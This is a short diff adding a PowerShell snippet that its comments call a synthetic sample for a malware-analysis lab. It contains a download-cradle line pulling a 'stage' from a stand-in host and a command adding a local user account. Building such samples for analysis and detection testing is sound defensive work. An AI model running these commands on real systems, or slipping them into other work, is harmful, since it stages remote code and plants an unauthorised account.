@@ -1,0 +1,4 @@
+# Synthetic sample for the Verdict lab. Upload it for analysis; do not run it.
+# example.com is reserved for documentation, so there is no payload to fetch.
+$stage = (New-Object Net.WebClient).DownloadString('http://payload.example.com/stage.txt')
+net user /add verdict_pilot
